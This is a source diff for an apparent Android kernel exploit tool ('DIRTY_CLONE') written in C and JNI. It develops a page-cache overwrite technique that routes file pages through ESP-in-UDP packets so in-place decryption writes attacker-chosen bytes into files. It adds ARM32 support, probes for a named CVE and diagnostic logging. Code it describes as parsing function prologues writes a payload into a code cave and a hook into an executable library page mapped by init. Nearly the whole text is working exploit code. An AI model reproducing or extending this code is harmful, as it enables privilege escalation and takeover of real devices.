@@ -38,6 +38,9 @@
 
 #include <sys/un.h>
 #include "gro_iv_tab.h"
+#if defined(__arm__) && !defined(__aarch64__)
+#include "aes256_sw.h"
+#endif
 
 #define TAG "DIRTY_CLONE"
 #define LOGD(...) __android_log_print(ANDROID_LOG_DEBUG, TAG, __VA_ARGS__)  /* Debug-level logcat wrapper */
@@ -233,8 +236,11 @@ static void log_append(const char *fmt, ...) {
 }
 
 /* ═══════════════════════════════════════════════════════════════════════
- * AES-256 Key Expansion (NEON)
+ * AES-256 key handling.  ARMv8 uses AES/NEON instructions; ARMv7 uses the
+ * portable implementation because vaese/vaesdq are illegal there.
  * ═══════════════════════════════════════════════════════════════════════ */
+
+#if defined(__aarch64__) || defined(__ARM_FEATURE_CRYPTO)
 
 static uint8x16_t aes256_rk[15];  /* AES-256 encryption round keys — 15 keys (initial + 14 rounds) expanded from 256-bit key via FIPS 197 key schedule */
 
@@ -352,6 +358,22 @@ static void aes256_ecb_decrypt_block(const uint8_t in[16], uint8_t out[16]) {
     blk = aes256_ecb_decrypt(blk);
     vst1q_u8(out, blk);
 }
+
+#else
+
+static uint8_t g_arm32_aes_key[32];
+
+static void aes256_key_expand(const uint8_t key[32]) {
+    memcpy(g_arm32_aes_key, key, sizeof(g_arm32_aes_key));
+}
+
+static void aes256_prepare_decrypt_keys(void) {}
+
+static void aes256_ecb_decrypt_block(const uint8_t in[16], uint8_t out[16]) {
+    dc_sw_aes256_decrypt_block(g_arm32_aes_key, in, out);
+}
+
+#endif
 
 /* ═══════════════════════════════════════════════════════════════════════
  * SHA-256 (FIPS 180-4) — plain C, used only for HMAC (~44 calls/run)
@@ -505,8 +527,10 @@ static void compute_cbc_iv(const uint8_t old_content[16],
  *   splice:   [16 bytes from file]        = CT_LEN bytes (page-cache-backed)
  *   vmsplice: [HMAC truncated]            = ICV_LEN bytes
  *
- * authenc(hmac(sha256),cbc(aes)) verifies HMAC FIRST, then decrypts.
- * HMAC covers: ESP_hdr || IV || ciphertext.
+ * For the legacy 3.10 route the SA is encryption-only, so the packet is
+ * exactly ESP_hdr || IV || ciphertext (40 bytes).  The authenticated CBC
+ * form remains supported when icv_len is non-zero; in that form the ICV
+ * covers ESP_hdr || IV || ciphertext.
  * ═══════════════════════════════════════════════════════════════════════ */
 
 #define ESP_HDR_LEN    8    /* IPsec ESP header: SPI(4 bytes) + Sequence Number(4 bytes) per RFC 4303 Section 2 */
@@ -551,13 +575,15 @@ static int do_cbc_block_splice(int target_fd, int file_offset,      /* fd to the
     esp_hdr[6] = (seq_num >> 8)  & 0xff;
     esp_hdr[7] = seq_num & 0xff;
 
-    /* 4. Compute HMAC-SHA256 over (ESP_hdr || IV || ciphertext) */
-    uint8_t hmac_msg[HMAC_INPUT_LEN];
-    memcpy(hmac_msg, esp_hdr, ESP_HDR_LEN);
-    memcpy(hmac_msg + ESP_HDR_LEN, iv, CBC_IV_LEN);
-    memcpy(hmac_msg + ESP_HDR_LEN + CBC_IV_LEN, old_content, CBC_CT_LEN);
-    uint8_t hmac_full[32];
-    hmac_sha256(hmac_key, hmac_key_len, hmac_msg, HMAC_INPUT_LEN, hmac_full);
+    /* 4. Compute the optional HMAC-SHA256 over (ESP_hdr || IV || ciphertext). */
+    uint8_t hmac_full[32] = {0};
+    if (icv_len > 0) {
+        uint8_t hmac_msg[HMAC_INPUT_LEN];
+        memcpy(hmac_msg, esp_hdr, ESP_HDR_LEN);
+        memcpy(hmac_msg + ESP_HDR_LEN, iv, CBC_IV_LEN);
+        memcpy(hmac_msg + ESP_HDR_LEN + CBC_IV_LEN, old_content, CBC_CT_LEN);
+        hmac_sha256(hmac_key, hmac_key_len, hmac_msg, HMAC_INPUT_LEN, hmac_full);
+    }
 
     /* 5. Create pipe */
     int pipefd[2];
@@ -588,13 +614,15 @@ static int do_cbc_block_splice(int target_fd, int file_offset,      /* fd to the
         return -1;
     }
 
-    /* 8. vmsplice ICV (truncated HMAC) */
-    struct iovec iov2 = { .iov_base = hmac_full, .iov_len = icv_len };
-    ret = vmsplice(pipefd[1], &iov2, 1, SPLICE_F_GIFT);
-    if (ret != icv_len) {
-        log_append("  ERROR: vmsplice(ICV): %zd (%s)\n", ret, strerror(errno));
-        close(pipefd[0]); close(pipefd[1]);
-        return -1;
+    /* 8. Optional ICV (truncated HMAC). */
+    if (icv_len > 0) {
+        struct iovec iov2 = { .iov_base = hmac_full, .iov_len = (size_t)icv_len };
+        ret = vmsplice(pipefd[1], &iov2, 1, SPLICE_F_GIFT);
+        if (ret != icv_len) {
+            log_append("  ERROR: vmsplice(ICV): %zd (%s)\n", ret, strerror(errno));
+            close(pipefd[0]); close(pipefd[1]);
+            return -1;
+        }
     }
 
     /* 9. splice pipe -> UDP.  On some kernels the UDP splice returns after
@@ -694,7 +722,8 @@ static int verify_write(const char *filepath, int file_offset,
  * ═══════════════════════════════════════════════════════════════════════ */
 
 static int create_udp_socket(int encap_port, int sender_port) {
-    int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    /* Match the legacy runner's AF_INET/SOCK_DGRAM/0 socket choice. */
+    int sock = socket(AF_INET, SOCK_DGRAM, 0);
     if (sock < 0) {
         log_append("ERROR: socket(): %s\n", strerror(errno));
         return -1;
@@ -702,16 +731,18 @@ static int create_udp_socket(int encap_port, int sender_port) {
     int opt = 1;
     setsockopt(sock, SOL_SOCKET, SO_REUSEADDR, &opt, sizeof(opt));
 
-    /* The XFRM SA's UDP encapsulation template names this source port.  If the
-     * ESP packets leave from a different port, the output policy finds no
-     * matching SA and splice() fails with EPERM. */
-    struct sockaddr_in src;
-    memset(&src, 0, sizeof(src));
-    src.sin_family = AF_INET;
-    src.sin_port = htons((uint16_t)sender_port);
-    src.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
-    if (sender_port > 0 && bind(sock, (struct sockaddr *)&src, sizeof(src)) < 0)
-        log_append("WARNING: bind sender port %d: %s\n", sender_port, strerror(errno));
+    /* The legacy Android runner binds the native sender to the same source
+     * port recorded in the XFRM encapsulation template. */
+    if (sender_port > 0) {
+        struct sockaddr_in src;
+        memset(&src, 0, sizeof(src));
+        src.sin_family = AF_INET;
+        src.sin_port = htons((uint16_t)sender_port);
+        src.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+        if (bind(sock, (struct sockaddr *)&src, sizeof(src)) < 0)
+            log_append("WARNING: bind sender port %d: %s\n",
+                       sender_port, strerror(errno));
+    }
 
     struct sockaddr_in addr;
     memset(&addr, 0, sizeof(addr));
@@ -725,7 +756,8 @@ static int create_udp_socket(int encap_port, int sender_port) {
         return -1;
     }
 
-    log_append("UDP socket %d -> 127.0.0.1:%d (fd=%d)\n", sender_port, encap_port, sock);
+    log_append("UDP socket source=%d -> 127.0.0.1:%d (fd=%d)\n",
+               sender_port, encap_port, sock);
     return sock;
 }
 
@@ -1743,6 +1775,128 @@ Java_com_dirty_clone_Native_nativeRestore(
 }
 
 /*
+ * Disposable CBC probe. It exercises the exact legacy packet path against
+ * an app-owned file, so a failed target-library run can be separated from a
+ * kernel/XFRM path that never performs the page-cache write.
+ */
+JNIEXPORT jstring JNICALL
+Java_com_dirty_clone_Native_nativeCbcProbe(
+    JNIEnv *env, jclass clazz, jint encapPort, jint senderPort, jint spiValue,
+    jstring path, jint off, jint seqIn)
+{
+    (void)clazz;
+    char out[512];
+    const char *p = (*env)->GetStringUTFChars(env, path, NULL);
+    if (!p) return (*env)->NewStringUTF(env, "cbc-probe: path error");
+
+    static const uint8_t aes_key[32] = {
+        0x41,0x42,0x43,0x44,0x45,0x46,0x47,0x48,
+        0x49,0x4a,0x4b,0x4c,0x4d,0x4e,0x4f,0x50,
+        0x51,0x52,0x53,0x54,0x55,0x56,0x57,0x58,
+        0x59,0x5a,0x30,0x31,0x32,0x33,0x34,0x35
+    };
+    /* A valid one-block ESP/CBC plaintext: a minimal UDP datagram followed
+     * by ESP pad-length 0 and next-header UDP.  The Java side writes its
+     * AES-CBC ciphertext so this probe exercises the normal transport path,
+     * independent of the page-cache alias. */
+    static const uint8_t desired[16] = {
+        0x04,0xd2,0x04,0xd3,0x00,0x0e,0x00,0x00,
+        'D','C','T','E','S','T',0x00,17
+    };
+
+    int fd = open(p, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) {
+        snprintf(out, sizeof(out), "cbc-probe: open %s: %s", p, strerror(errno));
+        (*env)->ReleaseStringUTFChars(env, path, p);
+        return (*env)->NewStringUTF(env, out);
+    }
+    uint8_t old_content[16];
+    if (pread(fd, old_content, sizeof(old_content), (off_t)off) !=
+        (ssize_t)sizeof(old_content)) {
+        snprintf(out, sizeof(out), "cbc-probe: read: %s", strerror(errno));
+        close(fd);
+        (*env)->ReleaseStringUTFChars(env, path, p);
+        return (*env)->NewStringUTF(env, out);
+    }
+
+    /* Keep a shared mapping of the same file page alive while the packet is
+     * processed.  The real target is an executable page already mapped by
+     * init; this makes the disposable probe exercise the same page-cache alias
+     * rather than only a plain pread() view. */
+    long probe_ps = sysconf(_SC_PAGESIZE);
+    void *probe_map = MAP_FAILED;
+    uint8_t *probe_byte = NULL;
+    uint8_t mapped_before = 0;
+    if (probe_ps > 0) {
+        off_t page_off = (off_t)off & ~((off_t)probe_ps - 1);
+        probe_map = mmap(NULL, (size_t)probe_ps, PROT_READ, MAP_SHARED,
+                         fd, page_off);
+        if (probe_map != MAP_FAILED) {
+            probe_byte = (uint8_t *)probe_map + ((off_t)off - page_off);
+            mapped_before = *probe_byte;
+        }
+    }
+
+    aes256_key_expand(aes_key);
+    aes256_prepare_decrypt_keys();
+    int sock = create_udp_socket((int)encapPort, (int)senderPort);
+    if (sock < 0) {
+        snprintf(out, sizeof(out), "cbc-probe: UDP setup failed");
+        if (probe_map != MAP_FAILED) munmap(probe_map, (size_t)probe_ps);
+        close(fd);
+        (*env)->ReleaseStringUTFChars(env, path, p);
+        return (*env)->NewStringUTF(env, out);
+    }
+    /* First send the same ESP packet from an ordinary user buffer.  It cannot
+     * modify the file, but it distinguishes an XFRM/UDP tuple problem from a
+     * splice/GRO-specific problem on legacy kernels. */
+    uint8_t plain[ESP_HDR_LEN + CBC_IV_LEN + CBC_CT_LEN];
+    uint8_t plain_iv[CBC_IV_LEN];
+    compute_cbc_iv(old_content, desired, plain_iv);
+    plain[0] = ((uint32_t)spiValue >> 24) & 0xff;
+    plain[1] = ((uint32_t)spiValue >> 16) & 0xff;
+    plain[2] = ((uint32_t)spiValue >> 8) & 0xff;
+    plain[3] = (uint32_t)spiValue & 0xff;
+    uint32_t plain_seq = (uint32_t)seqIn;
+    plain[4] = (plain_seq >> 24) & 0xff;
+    plain[5] = (plain_seq >> 16) & 0xff;
+    plain[6] = (plain_seq >> 8) & 0xff;
+    plain[7] = plain_seq & 0xff;
+    memcpy(plain + ESP_HDR_LEN, plain_iv, CBC_IV_LEN);
+    memcpy(plain + ESP_HDR_LEN + CBC_IV_LEN, old_content, CBC_CT_LEN);
+    ssize_t plain_rc = send(sock, plain, sizeof(plain), 0);
+
+    int rc = do_cbc_block_splice(fd, (int)off, old_content, desired,
+                                 NULL, 0, 0, (uint32_t)spiValue,
+                                 plain_seq + 1, sock);
+    usleep(150000);
+
+    uint8_t now[16] = {0};
+    ssize_t got = pread(fd, now, sizeof(now), (off_t)off);
+    int matches = 0;
+    if (got == (ssize_t)sizeof(now)) {
+        for (int i = 0; i < 16; i++)
+            if (now[i] == desired[i]) matches++;
+    }
+    uint8_t mapped_after = probe_byte ? *probe_byte : 0;
+    int mapped_matches = 0;
+    if (probe_byte) {
+        for (int i = 0; i < 16; i++) {
+            if (probe_byte[i] == desired[i]) mapped_matches++;
+        }
+    }
+    if (probe_map != MAP_FAILED) munmap(probe_map, (size_t)probe_ps);
+    close(sock);
+    close(fd);
+    (*env)->ReleaseStringUTFChars(env, path, p);
+    snprintf(out, sizeof(out),
+             "cbc-probe: plain=%zd/%zu splice=%s pread=%d/16 map=%02x->%02x mapmatch=%d/16",
+             plain_rc, sizeof(plain), rc >= 0 ? "ok" : "failed", matches,
+             mapped_before, mapped_after, mapped_matches);
+    return (*env)->NewStringUTF(env, out);
+}
+
+/*
  * CVE-2026-43503 feasibility probe: one ESP-in-UDP packet whose ciphertext is
  * a page-cache page, sent to a local UdpEncapsulationSocket in the hope that
  * GRO coalesces it and drops SKBFL_SHARED_FRAG before ESP decrypts in place.
@@ -1750,7 +1904,7 @@ Java_com_dirty_clone_Native_nativeRestore(
  */
 JNIEXPORT jstring JNICALL
 Java_com_dirty_clone_Native_nativeGroProbe(
-    JNIEnv *env, jclass clazz, jint encapPort, jint spiValue,
+    JNIEnv *env, jclass clazz, jint encapPort, jint senderPort, jint spiValue,
     jstring path, jint off, jint desired, jint seqIn)
 {
     (void)clazz;
@@ -1781,6 +1935,19 @@ Java_com_dirty_clone_Native_nativeGroProbe(
         close(fd);
         (*env)->ReleaseStringUTFChars(env, path, p);
         return (*env)->NewStringUTF(env, out);
+    }
+    if (senderPort > 0) {
+        struct sockaddr_in src;
+        memset(&src, 0, sizeof(src));
+        src.sin_family = AF_INET;
+        src.sin_port = htons((uint16_t)senderPort);
+        src.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+        if (bind(sock, (struct sockaddr *)&src, sizeof(src)) < 0) {
+            snprintf(out, sizeof(out), "gro: bind %d: %s", senderPort, strerror(errno));
+            close(sock); close(fd);
+            (*env)->ReleaseStringUTFChars(env, path, p);
+            return (*env)->NewStringUTF(env, out);
+        }
     }
     struct sockaddr_in dst;
     memset(&dst, 0, sizeof(dst));
@@ -1849,6 +2016,7 @@ Java_com_dirty_clone_Native_nativeGroProbe(
 static uint32_t g_gro_spi;
 static int g_gro_sender_port;
 static int g_gro_delay_us = 2000;
+static int g_gro_diag_writes;
 
 /* Restore point: original bytes of the whole page tail we touch. */
 static uint8_t *g_gro_saved = NULL;
@@ -1940,7 +2108,13 @@ static int skip_aarch64_landing_pad(int fd, off_t *file_offset,
 static int gro_write_byte(int fd, int sock, int off, unsigned char desired,
                           uint32_t seq) {
     unsigned char cur = 0;
-    if (pread(fd, &cur, 1, off) != 1) return -errno;
+    if (pread(fd, &cur, 1, off) != 1) {
+        int e = errno;
+        if (g_gro_diag_writes < 4)
+            log_append("gro: pread off=0x%x failed errno=%d (%s)\n",
+                       off, e, strerror(e));
+        return -e;
+    }
 #if defined(__arm__) && !defined(__aarch64__)
     /* Older 32-bit kernels can complete the UDP receive asynchronously.  Do
      * not advance the relay until the page-cache byte is observable; this
@@ -1959,27 +2133,57 @@ static int gro_write_byte(int fd, int sock, int off, unsigned char desired,
     hdr[14] = (uint8_t)(nonce >> 8);
     hdr[15] = (uint8_t)(nonce & 0xff);
 
-    if (send(sock, hdr, sizeof(hdr), MSG_MORE) != (ssize_t)sizeof(hdr))
-        return -errno;
+    ssize_t nh = send(sock, hdr, sizeof(hdr), MSG_MORE);
+    if (nh != (ssize_t)sizeof(hdr)) {
+        int e = errno;
+        if (g_gro_diag_writes < 4)
+            log_append("gro: header off=0x%x seq=%u send=%zd errno=%d (%s)\n",
+                       off, seq, nh, e, strerror(e));
+        return -e;
+    }
 
     int pp[2];
-    if (pipe(pp) < 0) return -errno;
+    if (pipe(pp) < 0) {
+        int e = errno;
+        if (g_gro_diag_writes < 4)
+            log_append("gro: pipe off=0x%x errno=%d (%s)\n",
+                       off, e, strerror(e));
+        return -e;
+    }
     size_t len = 4096 - ((size_t)off & 4095);
     loff_t o = (loff_t)off;
     ssize_t n1 = splice(fd, &o, pp[1], NULL, len, SPLICE_F_MOVE);
+    int e1 = errno;
     ssize_t n2 = splice(pp[0], NULL, sock, NULL, len, SPLICE_F_MOVE | SPLICE_F_MORE);
+    int e2 = errno;
     uint8_t trail[18];
     memset(trail, 0, sizeof(trail));
     trail[1] = 17;
     ssize_t n3 = send(sock, trail, sizeof(trail), 0);
+    int e3 = errno;
     close(pp[0]);
     close(pp[1]);
+    int diag = g_gro_diag_writes < 4;
+    g_gro_diag_writes++;
+    if (diag)
+        log_append("gro: off=0x%x cur=%02x want=%02x seq=%u len=%zu n1=%zd/e%d n2=%zd/e%d n3=%zd/e%d\n",
+                   off, cur, desired, seq, len, n1, e1, n2, e2, n3, e3);
     if (n1 < 0 || n2 < 0 || n3 != (ssize_t)sizeof(trail)) return -EIO;
 #if defined(__arm__) && !defined(__aarch64__)
     for (int attempt = 0; attempt < 4; attempt++) {
         usleep(5000);
         unsigned char check = 0;
         if (pread(fd, &check, 1, off) == 1 && check == desired) return 0;
+    }
+    if (diag) {
+        unsigned char check = 0;
+        int e = errno;
+        if (pread(fd, &check, 1, off) == 1)
+            log_append("gro: verify off=0x%x observed=%02x expected=%02x\n",
+                       off, check, desired);
+        else
+            log_append("gro: verify off=0x%x read failed errno=%d (%s)\n",
+                       off, e, strerror(e));
     }
     return -EIO;
 #endif
@@ -1997,6 +2201,7 @@ typedef struct {
     uint32_t func_va;
     uint16_t push_mask;
     uint32_t stack_alloc;
+    uint8_t result_reg;
     uint8_t prologue[8];
     uint8_t epilogue[8];
 } arm32_target_t;
@@ -2103,11 +2308,31 @@ static int parse_arm32_target(int fd, arm32_target_t *target) {
             (ssize_t)sizeof(mov)) {
         return -EIO;
     }
-    /* The ELF file is little-endian: llvm-objdump prints this as e92d 4ff0,
-     * while the uint32_t read from disk is 0x4ff0e92d. */
-    if (push != 0x4ff0e92dU || (sub & 0xff80U) != 0xb080U || mov != 0x4683U) {
+    /* The ELF file is little-endian: llvm-objdump prints the push.w as
+     * e92d <reglist>, while the uint32_t read from disk has the halfwords
+     * reversed (for example, 0x43f0e92d on the SM-T357W).  Android's ARM32
+     * libbase builds use this standard Thumb-2 frame shape, but the compiler
+     * is free to choose which callee-saved register holds the incoming r0 and
+     * which callee-saved registers are saved. */
+    uint16_t push_mask = (uint16_t)(push >> 16);
+    int saved_reg = -1;
+    if ((push & 0xffffU) != 0xe92dU ||
+        (push_mask & (1U << 14)) == 0 ||
+        (push_mask & 0x3000U) != 0 ||
+        (sub & 0xff80U) != 0xb080U ||
+        (mov & 0xff00U) != 0x4600U) {
         log_append("arm32: unsupported target prologue %08x %04x %04x\n",
                    push, sub, mov);
+        return -ENOEXEC;
+    }
+    /* High-register Thumb MOV: MOV Rd, Rm, with Rm == r0. */
+    if (((mov >> 3) & 0x0fU) != 0)
+        return -ENOEXEC;
+    saved_reg = (int)((mov & 0x7U) | (((mov >> 7) & 1U) << 3));
+    if (saved_reg < 4 || saved_reg > 11 ||
+        (push_mask & (1U << saved_reg)) == 0) {
+        log_append("arm32: prologue MOV r%d,r0 is not backed by push mask 0x%04x\n",
+                   saved_reg, push_mask);
         return -ENOEXEC;
     }
 
@@ -2116,17 +2341,20 @@ static int parse_arm32_target(int fd, arm32_target_t *target) {
     memcpy(target->prologue + 6, &mov, 2);
     /* The push.w register-list mask is the high halfword in the
      * little-endian uint32_t representation (objdump prints e92d 4ff0). */
-    target->push_mask = (uint16_t)(push >> 16);
+    target->push_mask = push_mask;
     target->stack_alloc = (uint32_t)(sub & 0x7fU) * 4U;
+    target->result_reg = (uint8_t)saved_reg;
 
-    uint16_t mov_r0_r11 = 0x4658;
+    uint16_t mov_r0_saved = (uint16_t)(0x4600U |
+                                       (((uint32_t)saved_reg & 8U) << 4) |
+                                       ((uint32_t)saved_reg & 7U));
     uint16_t add_sp = (uint16_t)(0xb000U | (target->stack_alloc / 4U));
     uint32_t pop = 0xe8bd8000U | (target->push_mask & 0x0fffU);
-    memcpy(target->epilogue, &mov_r0_r11, 2);
+    memcpy(target->epilogue, &mov_r0_saved, 2);
     memcpy(target->epilogue + 2, &add_sp, 2);
     memcpy(target->epilogue + 4, &pop, 4);
-    log_append("arm32: Thumb prologue push=0x%04x stack=%u epilogue=%08x\n",
-               target->push_mask, target->stack_alloc, pop);
+    log_append("arm32: Thumb prologue push=0x%04x stack=%u result=r%d epilogue=%08x\n",
+               target->push_mask, target->stack_alloc, target->result_reg, pop);
     return 0;
 }
 
@@ -2166,7 +2394,8 @@ static jstring nativeGroRelayArm32(JNIEnv *env, jclass clazz,
                                    jbyteArray jCore, jbyteArray jKeyMaterial,
                                    jint seqStart) {
     (void)clazz;
-    if ((*env)->GetArrayLength(env, jKeyMaterial) >= 64)
+    jsize key_len = (*env)->GetArrayLength(env, jKeyMaterial);
+    if (key_len == 32 || key_len >= 64)
         return nativeGroRelayArm32Cbc(env, clazz, encapPort, senderPort,
                                       spiValue, jCore, jKeyMaterial, seqStart);
     log_clear();
@@ -2178,6 +2407,7 @@ static jstring nativeGroRelayArm32(JNIEnv *env, jclass clazz,
     g_gro_spi = (uint32_t)spiValue;
     g_gro_sender_port = (int)senderPort;
     g_gro_delay_us = 5000;
+    g_gro_diag_writes = 0;
     uint32_t seq = (uint32_t)seqStart;
     int fd = -1;
     int sock = -1;
@@ -2488,7 +2718,7 @@ static jstring nativeGroRelayArm32Cbc(JNIEnv *env, jclass clazz,
 
     jsize core_len = (*env)->GetArrayLength(env, jCore);
     jsize key_len = (*env)->GetArrayLength(env, jKeyMaterial);
-    if (core_len < 64 || (core_len % 2) != 0 || key_len < 64) {
+    if (core_len < 64 || (core_len % 2) != 0 || key_len < 32) {
         log_append("arm32-cbc: invalid core/key size %d/%d\n",
                    (int)core_len, (int)key_len);
         goto out;
@@ -2501,9 +2731,10 @@ static jstring nativeGroRelayArm32Cbc(JNIEnv *env, jclass clazz,
     if (!key_bytes) { log_append("arm32-cbc: key access failed\n"); goto out; }
 
     uint8_t aes_key[32];
-    uint8_t hmac_key[32];
+    uint8_t hmac_key[32] = {0};
     memcpy(aes_key, key_bytes, sizeof(aes_key));
-    memcpy(hmac_key, key_bytes + sizeof(aes_key), sizeof(hmac_key));
+    if (key_len >= 64)
+        memcpy(hmac_key, key_bytes + sizeof(aes_key), sizeof(hmac_key));
     (*env)->ReleaseByteArrayElements(env, jKeyMaterial, key_bytes, JNI_ABORT);
     key_bytes = NULL;
     aes256_key_expand(aes_key);
@@ -2641,18 +2872,18 @@ static jstring nativeGroRelayArm32Cbc(JNIEnv *env, jclass clazz,
 
     log_append("arm32-cbc: hook=0x%lx cave=0x%lx payload=%d padded=%d\n",
                (long)target.func_offset, (long)cave_off, final_size, write_size);
-    /* The Android 10 runner that works on legacy devices leaves the native
-     * sender ephemeral.  The Java remote-port argument is for the XFRM
-     * encapsulation endpoint; binding the native socket to it makes the
-     * Redmi's 4.9 input state reject the ESP packet as a protocol error. */
-    sock = create_udp_socket((int)encapPort, 0);
+    /* Match the Java XFRM encapsulation source port. */
+    sock = create_udp_socket((int)encapPort, (int)senderPort);
     if (sock < 0) { log_append("arm32-cbc: UDP setup failed\n"); goto out; }
 
+    int icv_len = key_len >= 64 ? 16 : 0;
+    log_append("arm32-cbc: packet profile=%s\n",
+               icv_len ? "authenc/56-byte" : "enc-only/40-byte");
     int failures = 0;
     for (int off = 0; off < write_size; off += 16) {
         int rc = do_cbc_block_splice(fd, (int)cave_off + off,
                                      cave_old + off, payload + off,
-                                     hmac_key, 32, 16, g_gro_spi, ++seq, sock);
+                                     hmac_key, 32, icv_len, g_gro_spi, ++seq, sock);
         if (rc < 0) failures++;
         usleep(5000);
     }
@@ -2663,7 +2894,7 @@ static jstring nativeGroRelayArm32Cbc(JNIEnv *env, jclass clazz,
     }
 
     int hook_rc = do_cbc_block_splice(fd, (int)hook_block_off,
-                                      hook_old, hook_new, hmac_key, 32, 16,
+                                      hook_old, hook_new, hmac_key, 32, icv_len,
                                       g_gro_spi, ++seq, sock);
     usleep(150000);
     if (hook_rc < 0) {
